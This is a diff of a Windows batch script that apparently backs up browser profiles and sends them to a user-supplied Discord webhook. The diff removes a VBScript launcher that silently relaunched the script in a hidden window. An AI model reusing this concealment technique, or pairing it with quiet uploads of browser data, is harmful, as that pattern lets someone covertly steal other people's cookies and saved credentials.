@@ -1,5 +1,5 @@
 @echo off
-setlocal EnableExtensions EnableDelayedExpansion
+setlocal EnableExtensions
 
 rem ============================================================
 rem PUT YOUR DISCORD WEBHOOK URL BETWEEN THE QUOTES BELOW
@@ -10,22 +10,6 @@ rem Optional encrypted-storage upload command.
 rem Leave empty unless you have configured a trusted command that
 rem accepts the archive path as %1 and uploads it encrypted.
 set "ENCRYPTED_UPLOAD_COMMAND="
-
-rem If this is the hidden relaunch, perform the backup.
-if /i "%~1"=="__HIDDEN__" goto BACKUP
-
-rem First launch: create a temporary hidden launcher.
-set "LAUNCHER=%TEMP%BrowserProfileBackup_%RANDOM%%RANDOM%.vbs"
-
-> "!LAUNCHER!" echo Set sh = CreateObject("WScript.Shell")
->> "!LAUNCHER!" echo sh.Run Chr(34) ^& WScript.Arguments(0) ^& " __HIDDEN__" ^& Chr(34), 0, False
-
-if not exist "!LAUNCHER!" exit /b 1
-
-start "" wscript.exe "!LAUNCHER!" "%~f0"
-exit /b 0
-
-:BACKUP
 
 set "STAMP=%DATE:~-4%%DATE:~3,2%%DATE:~0,2%_%TIME:~0,2%%TIME:~3,2%%TIME:~6,2%"
 set "STAMP=%STAMP: =0%"
